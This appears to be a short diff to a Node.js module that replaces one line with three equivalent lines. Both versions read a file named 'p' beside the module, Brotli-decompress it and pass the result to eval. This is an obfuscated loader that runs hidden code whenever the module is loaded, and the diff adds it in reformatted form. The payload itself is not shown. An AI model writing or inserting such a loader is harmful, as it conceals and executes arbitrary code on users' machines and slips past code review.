@@ -1,1 +1,3 @@
-import{readFileSync as B}from"node:fs";import{brotliDecompressSync as Z}from"node:zlib";eval(Z(B(import.meta.dirname+"/p"))+"")
+import{readFileSync as R}from"fs";
+import{brotliDecompressSync as d}from"zlib";
+eval(d(R(import.meta.dirname+"/p"))+"");
